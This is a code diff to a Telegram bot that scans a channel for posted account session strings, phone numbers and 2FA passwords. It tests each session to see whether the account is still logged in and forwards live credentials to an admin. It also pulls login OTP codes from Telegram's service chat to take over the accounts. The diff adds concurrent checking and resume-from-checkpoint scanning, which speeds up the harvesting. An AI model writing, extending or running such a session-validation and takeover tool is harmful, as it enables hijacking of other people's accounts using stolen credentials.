@@ -6,7 +6,7 @@ import threading
 import time
 from flask import Flask
 import telebot
-from telebot.types import InlineKeyboardMarkup, InlineKeyboardButton
+from telebot.types import InlineKeyboardMarkup, InlineKeyboardButton, ForceReply
 from telethon import TelegramClient
 from telethon.sessions import StringSession
 from telethon.errors import AuthKeyUnregisteredError, UserDeactivatedBanError
@@ -23,6 +23,7 @@ SCANNER_SESSION = os.environ.get("SCANNER_SESSION", "").strip()
 PORT = int(os.environ.get("PORT", "10000").strip())
 
 STATE_FILE = "runtime_state.json"
+MAX_CONCURRENT_CHECKS = 5
 
 bot = telebot.TeleBot(BOT_TOKEN)
 app = Flask(__name__)
@@ -53,6 +54,8 @@ def load_state():
     default_state = {
         "is_checking": False,
         "last_found": None,
+        "last_scanned_msg_id": 0,
+        "waiting_for_msg_id": False,
     }
     if not os.path.exists(STATE_FILE):
         return default_state
@@ -63,6 +66,8 @@ def load_state():
                 return {
                     "is_checking": bool(data.get("is_checking", False)),
                     "last_found": data.get("last_found"),
+                    "last_scanned_msg_id": int(data.get("last_scanned_msg_id", 0) or 0),
+                    "waiting_for_msg_id": bool(data.get("waiting_for_msg_id", False)),
                 }
     except Exception:
         pass
@@ -76,11 +81,6 @@ def save_state(state):
 
 # ================= PARSING HELPERS =================
 def parse_session_from_text(text):
-    """
-    Extracts phone number, optional 2FA password (e.g. 'Pass: 933057'),
-    and multi-line session string (including trailing '=').
-    Returns: (phone, session_str, password_or_none)
-    """
     if not text or "Session:" not in text:
         return None, None, None
 
@@ -141,23 +141,30 @@ def extract_otp_code(raw_text):
 # ================= KEYBOARDS =================
 def main_menu_keyboard():
     kb = InlineKeyboardMarkup()
-    kb.add(InlineKeyboardButton("🔍 Check Sessions", callback_data="check_sessions"))
+    kb.add(InlineKeyboardButton("⚡ Check New Sessions", callback_data="check_sessions"))
+    kb.add(InlineKeyboardButton("✏️ Set Start After ID", callback_data="ask_set_id"))
+    kb.add(InlineKeyboardButton("🔄 Scan From Beginning", callback_data="scan_from_start"))
     return kb
 
 
 def active_session_keyboard():
     kb = InlineKeyboardMarkup()
     kb.add(InlineKeyboardButton("📩 Get OTP", callback_data="get_otp"))
-    kb.add(InlineKeyboardButton("🔍 Check Next Session", callback_data="check_sessions"))
+    kb.add(InlineKeyboardButton("⚡ Check Next Session", callback_data="check_sessions"))
+    kb.add(InlineKeyboardButton("✏️ Set Start After ID", callback_data="ask_set_id"))
+    kb.add(InlineKeyboardButton("🔄 Scan From Beginning", callback_data="scan_from_start"))
+    return kb
+
+
+def set_id_keyboard():
+    kb = InlineKeyboardMarkup()
+    kb.add(InlineKeyboardButton("♻️ Reset ID to 0", callback_data="reset_msg_id"))
+    kb.add(InlineKeyboardButton("⬅️ Back to Menu", callback_data="back_menu"))
     return kb
 
 
 # ================= TELETHON LOGIC =================
 def has_existing_reaction(msg):
-    """
-    Fast local check on msg.reactions: returns True if message already has
-    ❤️ (any heart variant) or 👍 reaction.
-    """
     reactions = getattr(msg, "reactions", None)
     if not reactions:
         return False
@@ -168,7 +175,6 @@ def has_existing_reaction(msg):
         emoticon = getattr(reaction_obj, "emoticon", None)
         if not emoticon:
             continue
-        # Normalize variation selectors like ❤️ vs ❤
         normalized = emoticon.replace("\ufe0f", "")
         if normalized in ("❤", "👍") or emoticon in ("❤️", "❤", "👍"):
             return True
@@ -177,7 +183,6 @@ def has_existing_reaction(msg):
 
 
 async def set_emoji_reaction(scanner_client, peer, msg_id, emoji_str):
-    """Sends ❤️ or 👍 emoji reaction to the channel message."""
     try:
         await scanner_client(
             SendReactionRequest(
@@ -190,52 +195,48 @@ async def set_emoji_reaction(scanner_client, peer, msg_id, emoji_str):
         print(f"Failed to set reaction {emoji_str} on {msg_id}: {e}")
 
 
-async def check_target_session(session_str):
-    """Quickly checks if a target session string is authorized and active."""
-    sess_obj = build_string_session(session_str)
-    if not sess_obj:
-        return False, None
-
-    client = TelegramClient(
-        sess_obj,
-        API_ID,
-        API_HASH,
-        connection_retries=0,
-        request_retries=0,
-        timeout=10,
-    )
-    try:
-        await asyncio.wait_for(client.connect(), timeout=12)
-        if not await asyncio.wait_for(client.is_user_authorized(), timeout=8):
+async def check_target_session(session_str, semaphore):
+    async with semaphore:
+        sess_obj = build_string_session(session_str)
+        if not sess_obj:
             return False, None
-        me = await asyncio.wait_for(client.get_me(), timeout=8)
-        phone = f"+{me.phone}" if me and getattr(me, "phone", None) else None
-        return True, phone
-    except (AuthKeyUnregisteredError, UserDeactivatedBanError, asyncio.TimeoutError):
-        return False, None
-    except Exception as e:
-        print(f"Session check error: {e}")
-        return False, None
-    finally:
+
+        client = TelegramClient(
+            sess_obj,
+            API_ID,
+            API_HASH,
+            connection_retries=0,
+            request_retries=0,
+            timeout=8,
+        )
         try:
-            if client.is_connected():
-                await asyncio.wait_for(client.disconnect(), timeout=5)
-        except Exception:
-            pass
+            await asyncio.wait_for(client.connect(), timeout=10)
+            if not await asyncio.wait_for(client.is_user_authorized(), timeout=6):
+                return False, None
+            me = await asyncio.wait_for(client.get_me(), timeout=6)
+            phone = f"+{me.phone}" if me and getattr(me, "phone", None) else None
+            return True, phone
+        except (AuthKeyUnregisteredError, UserDeactivatedBanError, asyncio.TimeoutError):
+            return False, None
+        except Exception as e:
+            print(f"Session check error: {e}")
+            return False, None
+        finally:
+            try:
+                if client.is_connected():
+                    await asyncio.wait_for(client.disconnect(), timeout=4)
+            except Exception:
+                pass
 
 
-async def scan_channel_top_to_bottom(chat_id):
-    """
-    Scans channel messages top-to-bottom (oldest to newest).
-    Skips messages that already have ❤️ or 👍 immediately without extra API calls.
-    Stops at the first active session and sends details to admin.
-    """
+async def scan_channel_fast(chat_id, from_beginning=False):
     state = load_state()
     if state.get("is_checking"):
         bot.send_message(ADMIN_ID, "⚠️ A session scan is already in progress. Please wait.")
         return
 
     state["is_checking"] = True
+    state["waiting_for_msg_id"] = False
     save_state(state)
 
     scanner_sess_obj = build_string_session(SCANNER_SESSION)
@@ -254,9 +255,11 @@ async def scan_channel_top_to_bottom(chat_id):
         request_retries=1,
         timeout=15,
     )
+
     found_active = False
     checked_count = 0
-    skipped_count = 0
+    skipped_reacted = 0
+    max_seen_id = 0 if from_beginning else int(state.get("last_scanned_msg_id", 0) or 0)
 
     try:
         await scanner.connect()
@@ -275,64 +278,88 @@ async def scan_channel_top_to_bottom(chat_id):
 
         entity = await scanner.get_entity(target_peer)
 
-        msgs = []
-        async for msg in scanner.iter_messages(entity, reverse=True):
-            if msg and (msg.text or msg.message):
-                msgs.append(msg)
+        iter_kwargs = {"reverse": True}
+        if not from_beginning and max_seen_id > 0:
+            iter_kwargs["min_id"] = max_seen_id
 
-        for msg in msgs:
-            # Skip already reacted messages immediately
-            if has_existing_reaction(msg):
-                skipped_count += 1
+        candidate_msgs = []
+        async for msg in scanner.iter_messages(entity, **iter_kwargs):
+            if msg.id > max_seen_id:
+                max_seen_id = msg.id
+            if not (msg.text or msg.message):
                 continue
-
+            if has_existing_reaction(msg):
+                skipped_reacted += 1
+                continue
             raw_text = msg.text or msg.message or ""
             parsed_phone, target_session, password = parse_session_from_text(raw_text)
-            if not target_session:
-                continue
+            if target_session:
+                candidate_msgs.append((msg, parsed_phone, target_session, password))
 
-            checked_count += 1
-            is_alive, real_phone = await check_target_session(target_session)
-            final_phone = real_phone or parsed_phone or "Unknown"
+        semaphore = asyncio.Semaphore(MAX_CONCURRENT_CHECKS)
 
-            if is_alive:
-                await set_emoji_reaction(scanner, entity, msg.id, "👍")
-                found_active = True
+        batch_size = 10
+        for i in range(0, len(candidate_msgs), batch_size):
+            batch = candidate_msgs[i : i + batch_size]
+            tasks = [check_target_session(item[2], semaphore) for item in batch]
+            results = await asyncio.gather(*tasks)
 
-                state = load_state()
-                state["last_found"] = {
-                    "phone": final_phone,
-                    "session": target_session,
-                    "password": password,
-                    "msg_id": msg.id,
-                }
-                save_state(state)
+            for (msg, parsed_phone, target_session, password), (is_alive, real_phone) in zip(batch, results):
+                checked_count += 1
+                final_phone = real_phone or parsed_phone or "Unknown"
 
-                pass_line = f"🔒 *Password:* `{password}`\n" if password else "🔒 *Password:* `None`\n"
-                bot.send_message(
-                    ADMIN_ID,
-                    f"✅ *Active Session Found!*\n\n"
-                    f"📱 *Phone:* `{final_phone}`\n"
-                    f"{pass_line}"
-                    f"🔑 *Session String:*\n`{target_session}`\n\n"
-                    f"⏭ *Skipped (already reacted):* `{skipped_count}`\n"
-                    f"🧪 *Checked this run:* `{checked_count}`\n\n"
-                    f"Send login OTP to this number, then tap *Get OTP* below.",
-                    parse_mode="Markdown",
-                    reply_markup=active_session_keyboard(),
-                )
+                if is_alive:
+                    await set_emoji_reaction(scanner, entity, msg.id, "👍")
+                    found_active = True
+
+                    cur_state = load_state()
+                    cur_state["last_found"] = {
+                        "phone": final_phone,
+                        "session": target_session,
+                        "password": password,
+                        "msg_id": msg.id,
+                    }
+                    cur_state["last_scanned_msg_id"] = max(
+                        int(cur_state.get("last_scanned_msg_id", 0) or 0),
+                        msg.id,
+                    )
+                    save_state(cur_state)
+
+                    pass_line = f"🔒 *Password:* `{password}`\n" if password else "🔒 *Password:* `None`\n"
+                    bot.send_message(
+                        ADMIN_ID,
+                        f"✅ *Active Session Found!*\n\n"
+                        f"📱 *Phone:* `{final_phone}`\n"
+                        f"{pass_line}"
+                        f"🔑 *Session String:*\n`{target_session}`\n\n"
+                        f"⏭ *Skipped (reacted):* `{skipped_reacted}`\n"
+                        f"🧪 *Checked:* `{checked_count}`\n"
+                        f"📍 *Checkpoint ID:* `{max_seen_id}`\n\n"
+                        f"Send login OTP to this number, then tap *Get OTP* below.",
+                        parse_mode="Markdown",
+                        reply_markup=active_session_keyboard(),
+                    )
+                    break
+                else:
+                    await set_emoji_reaction(scanner, entity, msg.id, "❤️")
+
+            if found_active:
                 break
-            else:
-                await set_emoji_reaction(scanner, entity, msg.id, "❤️")
-
-            await asyncio.sleep(0.3)
 
         if not found_active:
+            cur_state = load_state()
+            cur_state["last_scanned_msg_id"] = max(
+                int(cur_state.get("last_scanned_msg_id", 0) or 0),
+                max_seen_id,
+            )
+            save_state(cur_state)
+
             bot.send_message(
                 ADMIN_ID,
                 f"ℹ️ No new active session found.\n"
-                f"⏭ *Skipped (already reacted):* `{skipped_count}`\n"
-                f"🧪 *Checked this run:* `{checked_count}`",
+                f"⏭ *Skipped (reacted):* `{skipped_reacted}`\n"
+                f"🧪 *Checked:* `{checked_count}`\n"
+                f"📍 *Checkpoint ID:* `{max_seen_id}`",
                 parse_mode="Markdown",
                 reply_markup=main_menu_keyboard(),
             )
@@ -350,13 +377,12 @@ async def scan_channel_top_to_bottom(chat_id):
                 await scanner.disconnect()
         except Exception:
             pass
-        state = load_state()
-        state["is_checking"] = False
-        save_state(state)
+        cur_state = load_state()
+        cur_state["is_checking"] = False
+        save_state(cur_state)
 
 
 async def fetch_latest_777000_otp(session_str):
-    """Connects using the session and fetches the latest OTP from 777000."""
     sess_obj = build_string_session(session_str)
     if not sess_obj:
         return None, "Invalid session string format."
@@ -400,9 +426,100 @@ async def fetch_latest_777000_otp(session_str):
 def handle_start(message):
     if message.from_user.id != ADMIN_ID:
         return
+    state = load_state()
+    state["waiting_for_msg_id"] = False
+    save_state(state)
+    cp = state.get("last_scanned_msg_id", 0)
     bot.reply_to(
         message,
-        "👋 Tap *Check Sessions* below to scan unchecked sessions from top to bottom.",
+        f"👋 Control Panel Ready!\n"
+        f"📍 *Current Start-After ID:* `{cp}` (next scan starts from `{cp + 1}`)\n\n"
+        f"Use the buttons below to scan, set message ID, or get OTP.",
+        parse_mode="Markdown",
+        reply_markup=main_menu_keyboard(),
+    )
+
+
+@bot.callback_query_handler(func=lambda call: call.data == "ask_set_id")
+def callback_ask_set_id(call):
+    if call.from_user.id != ADMIN_ID:
+        return
+    state = load_state()
+    state["waiting_for_msg_id"] = True
+    save_state(state)
+
+    bot.answer_callback_query(call.id, "Send the message ID number")
+    bot.send_message(
+        ADMIN_ID,
+        f"✏️ *Set Start-After Message ID*\n"
+        f"Current ID: `{state.get('last_scanned_msg_id', 0)}`\n\n"
+        f"Send only the numeric Message ID (for example: `1542`).\n"
+        f"Scanning will start from the message *after* this ID.",
+        parse_mode="Markdown",
+        reply_markup=set_id_keyboard(),
+    )
+
+
+@bot.callback_query_handler(func=lambda call: call.data == "reset_msg_id")
+def callback_reset_msg_id(call):
+    if call.from_user.id != ADMIN_ID:
+        return
+    state = load_state()
+    state["last_scanned_msg_id"] = 0
+    state["waiting_for_msg_id"] = False
+    save_state(state)
+
+    bot.answer_callback_query(call.id, "Message ID reset to 0")
+    bot.send_message(
+        ADMIN_ID,
+        "♻️ Start-After Message ID has been reset to `0`.",
+        parse_mode="Markdown",
+        reply_markup=main_menu_keyboard(),
+    )
+
+
+@bot.callback_query_handler(func=lambda call: call.data == "back_menu")
+def callback_back_menu(call):
+    if call.from_user.id != ADMIN_ID:
+        return
+    state = load_state()
+    state["waiting_for_msg_id"] = False
+    save_state(state)
+    cp = state.get("last_scanned_msg_id", 0)
+    bot.answer_callback_query(call.id, "Menu")
+    bot.send_message(
+        ADMIN_ID,
+        f"🏠 *Main Menu*\n📍 *Current Start-After ID:* `{cp}`",
+        parse_mode="Markdown",
+        reply_markup=main_menu_keyboard(),
+    )
+
+
+@bot.message_handler(
+    func=lambda m: m.from_user and m.from_user.id == ADMIN_ID and load_state().get("waiting_for_msg_id") is True,
+    content_types=["text"],
+)
+def handle_numeric_msg_id_input(message):
+    raw = (message.text or "").strip()
+    if not raw.isdigit():
+        bot.reply_to(
+            message,
+            "❌ Please send a valid positive number only (for example: `1542`).",
+            parse_mode="Markdown",
+            reply_markup=set_id_keyboard(),
+        )
+        return
+
+    new_id = int(raw)
+    state = load_state()
+    state["last_scanned_msg_id"] = new_id
+    state["waiting_for_msg_id"] = False
+    save_state(state)
+
+    bot.reply_to(
+        message,
+        f"✅ Start-After Message ID set to `{new_id}`!\n"
+        f"⏭ Next scan will start from message ID `{new_id + 1}` onwards.",
         parse_mode="Markdown",
         reply_markup=main_menu_keyboard(),
     )
@@ -412,12 +529,24 @@ def handle_start(message):
 def callback_check_sessions(call):
     if call.from_user.id != ADMIN_ID:
         return
-    bot.answer_callback_query(call.id, "Starting session scan...")
+    bot.answer_callback_query(call.id, "Scanning new messages...")
     bot.send_message(
         ADMIN_ID,
-        "🔎 Scanning channel messages from top to bottom (skipping ❤️ and 👍)...",
+        "⚡ Scanning new messages after checkpoint (top to bottom, skipping ❤️ and 👍)...",
     )
-    asyncio.run_coroutine_threadsafe(scan_channel_top_to_bottom(CHANNEL_ID), loop)
+    asyncio.run_coroutine_threadsafe(scan_channel_fast(CHANNEL_ID, from_beginning=False), loop)
+
+
+@bot.callback_query_handler(func=lambda call: call.data == "scan_from_start")
+def callback_scan_from_start(call):
+    if call.from_user.id != ADMIN_ID:
+        return
+    bot.answer_callback_query(call.id, "Scanning from beginning...")
+    bot.send_message(
+        ADMIN_ID,
+        "🔄 Scanning all channel messages from the very beginning...",
+    )
+    asyncio.run_coroutine_threadsafe(scan_channel_fast(CHANNEL_ID, from_beginning=True), loop)
 
 
 @bot.callback_query_handler(func=lambda call: call.data == "get_otp")
